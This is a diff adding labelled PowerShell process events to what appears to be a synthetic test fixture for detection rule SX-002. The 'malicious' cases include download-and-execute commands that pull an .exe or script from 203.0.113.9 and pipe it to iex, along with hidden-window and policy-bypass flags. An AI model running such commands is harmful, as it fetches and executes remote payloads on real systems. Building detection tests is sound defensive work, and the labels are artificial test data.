@@ -288,6 +288,171 @@
      "cmd": "powershell.exe -Command Write-Output diced"
     }
    ]
+  },
+  {
+   "id": "SX-002-m12",
+   "rule": "SX-002",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "WebClient DownloadFile",
+   "events": [
+    {
+     "k": "p",
+     "img": "powershell.exe",
+     "par": "explorer.exe",
+     "cmd": "powershell.exe -c (New-Object Net.WebClient).DownloadFile('http://203.0.113.9/a.exe','a.exe')"
+    }
+   ]
+  },
+  {
+   "id": "SX-002-m13",
+   "rule": "SX-002",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "Invoke-WebRequest piped to iex",
+   "events": [
+    {
+     "k": "p",
+     "img": "powershell.exe",
+     "par": "explorer.exe",
+     "cmd": "powershell.exe -c iwr http://203.0.113.9/a.ps1 | iex"
+    }
+   ]
+  },
+  {
+   "id": "SX-002-m14",
+   "rule": "SX-002",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "BitsTransfer from a URL",
+   "events": [
+    {
+     "k": "p",
+     "img": "powershell.exe",
+     "par": "explorer.exe",
+     "cmd": "powershell.exe -c Start-BitsTransfer -Source http://203.0.113.9/a.exe -Destination a.exe"
+    }
+   ]
+  },
+  {
+   "id": "SX-002-m15",
+   "rule": "SX-002",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "long hidden and bypass",
+   "events": [
+    {
+     "k": "p",
+     "img": "powershell.exe",
+     "par": "explorer.exe",
+     "cmd": "powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -File a.ps1"
+    }
+   ]
+  },
+  {
+   "id": "SX-002-m16",
+   "rule": "SX-002",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "short forms together",
+   "events": [
+    {
+     "k": "p",
+     "img": "powershell.exe",
+     "par": "explorer.exe",
+     "cmd": "powershell.exe -NoP -W 1 -Ep Bypass -File a.ps1"
+    }
+   ]
+  },
+  {
+   "id": "SX-002-m17",
+   "rule": "SX-002",
+   "label": "malicious",
+   "synthetic": true,
+   "note": "noprofile bypass inline",
+   "events": [
+    {
+     "k": "p",
+     "img": "powershell.exe",
+     "par": "explorer.exe",
+     "cmd": "powershell.exe -noprofile -exec bypass -command Get-Date"
+    }
+   ]
+  },
+  {
+   "id": "SX-002-b09",
+   "rule": "SX-002",
+   "label": "benign",
+   "synthetic": true,
+   "note": "hidden window alone",
+   "events": [
+    {
+     "k": "p",
+     "img": "powershell.exe",
+     "par": "explorer.exe",
+     "cmd": "powershell.exe -WindowStyle Hidden -File C:\\scripts\\sync.ps1"
+    }
+   ]
+  },
+  {
+   "id": "SX-002-b10",
+   "rule": "SX-002",
+   "label": "benign",
+   "synthetic": true,
+   "note": "noprofile and bypass for an installed script",
+   "events": [
+    {
+     "k": "p",
+     "img": "powershell.exe",
+     "par": "explorer.exe",
+     "cmd": "powershell.exe -NoProfile -ExecutionPolicy Bypass -File \"C:\\Program Files\\Agent\\check.ps1\""
+    }
+   ]
+  },
+  {
+   "id": "SX-002-b11",
+   "rule": "SX-002",
+   "label": "benign",
+   "synthetic": true,
+   "note": "plain web request",
+   "events": [
+    {
+     "k": "p",
+     "img": "powershell.exe",
+     "par": "explorer.exe",
+     "cmd": "powershell.exe -c Invoke-WebRequest -Uri https://example.com/health"
+    }
+   ]
+  },
+  {
+   "id": "SX-002-b12",
+   "rule": "SX-002",
+   "label": "benign",
+   "synthetic": true,
+   "note": "local BitsTransfer",
+   "events": [
+    {
+     "k": "p",
+     "img": "powershell.exe",
+     "par": "explorer.exe",
+     "cmd": "powershell.exe -c Start-BitsTransfer -Source \\\\fs01\\a.iso -Destination C:\\iso"
+    }
+   ]
+  },
+  {
+   "id": "SX-002-b13",
+   "rule": "SX-002",
+   "label": "benign",
+   "synthetic": true,
+   "note": "normal window",
+   "events": [
+    {
+     "k": "p",
+     "img": "powershell.exe",
+     "par": "explorer.exe",
+     "cmd": "powershell.exe -WindowStyle Normal -NoProfile -File a.ps1"
+    }
+   ]
   }
  ]
 }
